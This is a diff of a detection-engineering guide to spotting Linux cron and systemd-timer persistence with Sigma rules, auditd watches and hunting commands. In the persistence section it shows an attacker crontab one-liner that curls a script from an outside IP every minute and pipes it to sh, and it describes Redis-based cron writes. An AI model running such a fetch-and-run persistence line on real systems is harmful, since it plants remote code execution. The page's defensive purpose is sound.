@@ -17,9 +17,17 @@ attack: ["T1053.003", "T1053.006"]
 
 ## Persistence without root
 
-Once an attacker has code execution as `www-data` through a web shell, they want a way back in that survives the next deploy. The usual answer is one line, `(crontab -l; echo '* * * * * curl -s http://203.0.113.10/u.sh | sh') | crontab -`, which needs no privileges because every user may own a crontab. A more careful operator writes a systemd user timer instead. `systemctl --user enable` plus `loginctl enable-linger` keeps it running after logout, and fewer teams look in `~/.config/systemd/user/` than in `crontab -l`.
+A web shell running as `www-data` can install its own way back in. Every user may own a crontab. The usual answer is one line, which runs without root and survives the next deploy:
 
-Both leave the same trace on disk, a new file in a directory the scheduler reads. That makes `file_event` from Sysmon for Linux or Elastic Defend the source to build on. One rule catches the `crontab` command, a new file in `/etc/cron.d/` and a dropped timer unit, while a process rule has to guess every command that might write those files. Sysmon for Linux reports [new files only](/docs/sources/linux-macos#linux-file-creation). For lines appended to a file that already exists, put an auditd `-p wa` watch on `/etc/crontab`, `/etc/cron.d/` and the other cron directories that your configuration management rarely touches, and alert on the watch's key next to this rule.
+```bash
+(crontab -l; echo '* * * * * curl -s http://203.0.113.10/u.sh | sh') | crontab -
+```
+
+A more careful operator writes a systemd user timer instead. `systemctl --user enable` plus `loginctl enable-linger` keeps it running after logout, and fewer teams look in `~/.config/systemd/user/` than in `crontab -l`.
+
+Cron jobs and systemd timers leave the same trace on disk, a new file in a directory the scheduler reads. That makes `file_event` from Sysmon for Linux or Elastic Defend the source to build on. One rule catches the `crontab` command, a new file in `/etc/cron.d/` and a dropped timer unit, while a process rule has to guess every command that might write those files.
+
+Lines appended to an existing file need a second source. Sysmon for Linux reports [new files only](/docs/sources/linux-macos#linux-file-creation). Put an auditd `-p wa` watch on `/etc/crontab`, `/etc/cron.d/` and the other cron directories that your configuration management rarely touches, and alert on the watch's key next to this rule.
 
 | Scheduler | Files the attacker writes | Who can write them |
 | --- | --- | --- |
@@ -30,7 +38,7 @@ Both leave the same trace on disk, a new file in a directory the scheduler reads
 
 ## Common rule failures
 
-The rule below is SigmaHQ's [New Cron File Created](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/file_event/file_event_lnx_susp_cron_file_created.yml), trimmed to its selections. It was written on Debian. The test events come from a mixed fleet of Ubuntu web servers and Red Hat database hosts.
+SigmaHQ's [New Cron File Created](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/file_event/file_event_lnx_susp_cron_file_created.yml), trimmed to its selections below, was written on Debian. The test events come from a mixed fleet of Ubuntu web servers and Red Hat database hosts.
 
 ```sigma live exercise focus="7-18"
 title: New cron file created
@@ -62,12 +70,12 @@ level: low
 ]
 ```
 
-The Red Hat crontab and the user timer both get through. The `dpkg` upgrade alerts. Before reading on, try to fix the selections so the two missed events match, then decide where the `dpkg` exclusion belongs.
+The Red Hat crontab and the user timer both get through, while the `dpkg` upgrade alerts. Before reading on, try to fix the selections so the two missed events match, then decide where the `dpkg` exclusion belongs.
 
 ## How to fix it
 
 > [!SUCCESS]- Show the answer
-> Red Hat keeps user crontabs one level higher than Debian, directly in `/var/spool/cron/`, so matching that prefix covers both layouts and every user, root included. The systemd selection pairs a directory with a unit suffix, because `/etc/systemd/system/` also holds drop-in directories and symlinks that `systemctl enable` creates all day. Matching on `/systemd/user/` rather than a home directory matters because service accounts such as `postgres` have homes outside `/home`.
+> Match the `/var/spool/cron/` prefix. It covers both layouts and every user, root included. Red Hat keeps user crontabs directly in that directory, one level higher than Debian. The systemd selection pairs a directory with a unit suffix, because `/etc/systemd/system/` also holds drop-in directories and symlinks that `systemctl enable` creates all day. Matching on `/systemd/user/` rather than a home directory matters because service accounts such as `postgres` have homes outside `/home`.
 
 ```sigma live focus="7-23"
 title: Cron file or systemd timer created
@@ -123,33 +131,44 @@ filter:
   condition: not selection
 ```
 
-The filter matches the writer's full path, so the copy of `dpkg` in `/tmp` still alerts. The package-manager exclusion stays in the filter file rather than in the rule. SigmaHQ's own inline exclusion names four exact files and would need editing every time a package ships a new cron script. The prefix match also holds when Sysmon for Linux names the temporary file that `crontab` writes before renaming it into place, since both are in the same spool directory.
+The filter matches the writer's full path, so the copy of `dpkg` in `/tmp` still alerts. The package-manager exclusion stays in the filter file rather than in the rule. SigmaHQ's own inline exclusion names four exact files and would need editing every time a package ships a new cron script. The prefix match also holds when Sysmon for Linux names the temporary file that `crontab` writes before renaming it into place. Both are in the same spool directory.
 
 ## Cron's own log line
 
-Hosts without a file sensor still have one signal. When `crontab` installs a new table, it writes a `REPLACE` line to syslog (`/var/log/cron` on Red Hat, `/var/log/syslog` on Debian), and SigmaHQ's [Modifying Crontab](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/builtin/cron/lnx_cron_crontab_file_modification.yml) matches that keyword. It misses files dropped straight into `/etc/cron.d/` and every systemd timer, so treat it as the fallback for appliances that cannot run an agent.
+Hosts without a file sensor still log a `REPLACE` line to syslog when `crontab` installs a new table. It goes to `/var/log/cron` on Red Hat and `/var/log/syslog` on Debian, and SigmaHQ's [Modifying Crontab](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/builtin/cron/lnx_cron_crontab_file_modification.yml) matches that keyword. It misses files dropped straight into `/etc/cron.d/` and every systemd timer, so treat it as the fallback for appliances that cannot run an agent.
 
 ## Severity and hunting
 
-If your fleet runs on Puppet or Ansible, a new crontab owned by root is routine. Keep this rule at medium and add a second one at high with `User` values for web and database service accounts. Baseline application jobs first, as [Nextcloud's admin manual](https://docs.nextcloud.com/server/stable/admin_manual/configuration_server/background_jobs_configuration.html) runs its background jobs from the web server user's crontab.
+Keep the file rule at medium and add a second one at high with `User` values for web and database service accounts. If your fleet runs on Puppet or Ansible, a new crontab owned by root is routine. Baseline application jobs first. [Nextcloud's admin manual](https://docs.nextcloud.com/server/stable/admin_manual/configuration_server/background_jobs_configuration.html) runs its background jobs from the web server user's crontab.
 
-For a one-off hunt across hosts without a file sensor, list what already exists. `systemctl list-timers --all` and `ls -la /var/spool/cron/ /var/spool/cron/crontabs/ 2>/dev/null` show the system side, and `find / -path '*/systemd/user/*.timer' 2>/dev/null` finds user timers, which `list-timers` only shows with `--user` when you run it as their owner. Read any entry that runs `curl`, `wget` or a file in `/tmp` or `/dev/shm` line by line.
+For a one-off hunt across hosts without a file sensor, list what already exists:
+
+```bash
+# System timers and crontabs
+systemctl list-timers --all
+ls -la /var/spool/cron/ /var/spool/cron/crontabs/ 2>/dev/null
+
+# User timers
+find / -path '*/systemd/user/*.timer' 2>/dev/null
+```
+
+`list-timers` only shows user timers with `--user`, run as their owner. Read any entry that runs `curl`, `wget` or a file in `/tmp` or `/dev/shm` line by line.
 
 ## Hunting tips
 
-Elastic's [systemd timer hunt](https://github.com/elastic/detection-rules/blob/main/hunting/linux/queries/persistence_via_systemd_timers.toml) watches more directories than the timer row above. It adds `/etc/systemd/user/`, `/run/systemd/system/`, `~/.local/share/systemd/user/` and the generator directories such as `/etc/systemd/system-generators/`. A generator is a small program systemd runs at boot to write units, so a file dropped there needs no `.timer` suffix at all. Elastic's `at` rule watches `/var/spool/cron/atjobs/` and `/var/spool/atjobs/`. The first sits under the spool prefix this page alerts on, the second doesn't.
+A file dropped in a systemd generator directory needs no `.timer` suffix. A generator is a small program systemd runs at boot to write units. Elastic's [systemd timer hunt](https://github.com/elastic/detection-rules/blob/main/hunting/linux/queries/persistence_via_systemd_timers.toml) watches those directories, such as `/etc/systemd/system-generators/`. It also adds `/etc/systemd/user/`, `/run/systemd/system/` and `~/.local/share/systemd/user/`, which the timer rows above leave out. Elastic's `at` rule watches `/var/spool/cron/atjobs/` and `/var/spool/atjobs/`. The first sits under the spool prefix this page alerts on, the second doesn't.
 
 The writer can be a server process instead of a shell. Elastic's [RedisRaider rule](https://github.com/elastic/detection-rules/blob/main/rules/network/persistence_potential_redis_config_set_cron_persistence.toml) describes attackers pointing an exposed Redis server's `CONFIG SET dir` at `/etc/cron.d` or `/var/spool/cron`, setting `dbfilename`, storing the payload with `SET` and flushing it with `BGSAVE`. On a file sensor that shows up as a cron file written by `redis-server`, so add a selection for writers like `redis-server` and your web server at critical, outside the filter file. Datadog's report says the campaign gave the key a short expiry, so the Redis data itself may hold nothing by the time you look.
 
 ## Prevention and testing
 
-Few service accounts need a crontab. List the ones that do in `/etc/cron.allow`, and `crontab` refuses the rest. It has no effect on systemd user timers, so keep the file rule on those directories.
+List the few service accounts that need a crontab in `/etc/cron.allow`, and `crontab` refuses the rest. It has no effect on systemd user timers. Keep the file rule on those directories.
 
 ```bash
 echo root | sudo tee -a /etc/cron.allow
 ```
 
-[Atomic Red Team](/docs/detection-as-code/deployment#run-one-atomic-by-hand) runs on Linux through PowerShell. These two tests write `/etc/cron.d/persistevil` and a systemd service with its timer, and the fixed rule should alert on both.
+The fixed rule should alert on both [Atomic Red Team](/docs/detection-as-code/deployment#run-one-atomic-by-hand) tests below, which run on Linux through PowerShell. They write `/etc/cron.d/persistevil` and a systemd service with its timer.
 
 ```powershell
 Invoke-AtomicTest T1053.003 -TestGuids 078e69eb-d9fb-450e-b9d0-2e118217c846
